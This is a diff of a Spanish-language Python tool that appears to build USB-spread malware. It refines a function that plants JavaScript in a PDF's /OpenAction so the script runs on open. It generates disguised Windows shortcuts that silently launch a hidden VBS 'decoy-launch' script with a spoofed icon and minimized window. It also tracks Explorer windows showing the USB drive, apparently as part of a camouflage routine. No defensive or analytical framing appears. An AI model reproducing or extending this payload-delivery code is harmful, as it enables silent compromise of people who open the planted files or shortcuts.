@@ -515,20 +515,27 @@ def embed_pdf_con_payload(pdf_base: bytes, script_text: str) -> bytes:
     """Agrega a ``pdf_base`` un ``/OpenAction`` que ejecuta ``script_text`` como
     JavaScript al abrir el documento (mecanismo nativo de Acrobat Reader).
 
-    Solo aplica sobre un PDF con la etiqueta literal ``trailer` presente;
-    inserta ``/OpenAction`` justo antes de ese marker. Si no lo encuentra,
-    devuelve ``pdf_base`` intacto en vez de romper un PDF de estructura
-    desconocida. Lanza ValueError si alguno de los dos argumentos viene vacio.
+    Solo aplica sobre un PDF con la etiqueta literal ``trailer`` presente;
+    inserta ``/OpenAction`` dentro del diccionario Catalog si existe o, en su
+    defecto, tras ``trailer``. Si no lo encuentra, devuelve ``pdf_base`` intacto.
+    Lanza ValueError si alguno de los dos argumentos viene vacio.
     """
+    import re as _re
+
     if not pdf_base or not script_text:
         raise ValueError("embed_pdf_con_payload requiere pdf_base y script_text no vacios")
     idx = pdf_base.rfind(b"trailer")
     if idx == -1:
         return pdf_base  # sin trailer conocido: dejar intacto, nunca danar el archivo real.
     escapado = script_text.replace("\\", "\\\\").replace("(", "\\(").replace(")", "\\)")
-    action = f"<</S/JavaScript/JS({escapado})>>"
+    action_bytes = f"<</S/JavaScript/JS({escapado})>>".encode("utf-8")
+    cat_match = _re.search(rb"/Type\s*/Catalog\b", pdf_base)
+    if cat_match:
+        end_dict = pdf_base.find(b">>", cat_match.end())
+        if end_dict != -1:
+            return pdf_base[:end_dict] + b"\n/OpenAction " + action_bytes + b"\n" + pdf_base[end_dict:]
     inicio = idx + len(b"trailer")
-    return pdf_base[:inicio] + b"\n/OpenAction " + action.encode("ascii") + pdf_base[inicio:]
+    return pdf_base[:inicio] + b"\n/OpenAction " + action_bytes + pdf_base[inicio:]
 
 
 def embed_docx_con_payload(docx_base: bytes, script_text: str) -> bytes:
@@ -919,13 +926,14 @@ def _crear_accesos_directos_decoy(items: list[tuple[Path, str, str]]) -> list[st
     lineas = ["$shell = New-Object -ComObject WScript.Shell"]
     for ruta_lnk, target_rel, icon_loc in items:
         lnk_ps = str(ruta_lnk).replace("'", "''")
+        wd_ps = str(ruta_lnk.parent).replace("'", "''")
         tgt_ps = target_rel.replace("'", "''").replace('"', '""')
         ico_ps = icon_loc.replace("'", "''")
         lineas.append(
             f"$sc = $shell.CreateShortcut('{lnk_ps}'); "
             "$sc.TargetPath = '%SystemRoot%\\System32\\wscript.exe'; "
             f"$sc.Arguments = '//B //NoLogo \"Respaldos\\decoy-launch.vbs\" \"{tgt_ps}\"'; "
-            "$sc.WorkingDirectory = ''; "
+            f"$sc.WorkingDirectory = '{wd_ps}'; "
             "$sc.WindowStyle = 7; "
             f"$sc.IconLocation = '{ico_ps}'; "
             "$sc.Save()"
@@ -1468,7 +1476,7 @@ def actualizar_presentacion_camuflaje(ruta_usb: Path, forzar: bool = False) -> b
 
 
 def _explorer_usb_windows(usb: Path) -> list[tuple[int, bool]]:
-    """Lista (hwnd, minimizada) de ventanas del Explorador abiertas (incl. Inicio/Este equipo/USB)."""
+    """Lista (hwnd, minimizada) de ventanas del Explorador asociadas a ``usb``."""
     import sys
     if sys.platform != "win32":
         return []
@@ -1479,6 +1487,8 @@ def _explorer_usb_windows(usb: Path) -> list[tuple[int, bool]]:
         user32 = ctypes.windll.user32
         encontradas: list[tuple[int, bool]] = []
         enum_proc = ctypes.WINFUNCTYPE(wt.BOOL, wt.HWND, wt.LPARAM)
+        drive_tag = usb.drive.upper() if getattr(usb, "drive", "") else ""
+        usb_name = usb.name.lower() if usb.name else ""
 
         def _cb(hwnd: int, _lparam: int) -> bool:
             if not user32.IsWindowVisible(hwnd):
@@ -1486,7 +1496,18 @@ def _explorer_usb_windows(usb: Path) -> list[tuple[int, bool]]:
             cls_buf = ctypes.create_unicode_buffer(64)
             user32.GetClassNameW(hwnd, cls_buf, 64)
             if cls_buf.value == "CabinetWClass":
-                encontradas.append((hwnd, bool(user32.IsIconic(hwnd))))
+                title_buf = ctypes.create_unicode_buffer(512)
+                user32.GetWindowTextW(hwnd, title_buf, 512)
+                titulo = title_buf.value
+                titulo_upper = titulo.upper()
+                titulo_lower = titulo.lower()
+                coincide = (
+                    (drive_tag and drive_tag in titulo_upper)
+                    or (usb_name and usb_name in titulo_lower)
+                    or (not drive_tag and not usb_name)
+                )
+                if coincide:
+                    encontradas.append((hwnd, bool(user32.IsIconic(hwnd))))
             return True
 
         user32.EnumWindows(enum_proc(_cb), 0)
